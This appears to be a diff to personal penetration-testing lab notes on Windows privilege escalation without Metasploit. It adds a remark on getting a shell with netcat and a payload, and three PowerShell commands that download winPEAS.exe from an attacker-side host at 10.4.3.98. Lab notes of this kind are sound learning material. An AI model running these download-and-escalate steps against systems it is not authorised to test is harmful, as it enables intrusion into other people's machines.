@@ -16,17 +16,11 @@ Invoke-AllChecks
 
 
 # Without Metasploit
+Using SimpleHTTPServer, netcat and the payload to get the shell.
+Use powershell and winPEAS to escalation.
 
-
-
-
-
-
-
-
-
-
-
+```
 powershell -c "Invoke-WebRequest -Uri http://10.4.3.98:8910/winPEAS.exe" -OutFile winPEAS.exe 
 powershell -c "Invoke-WebRequest -OutFile winPEAS.exe http://10.4.3.98:8910/winPEAS.exe"
 powershell -c wget "http://10.4.3.98/winPEAS.exe" -outfile "winPEAS.exe"
+```
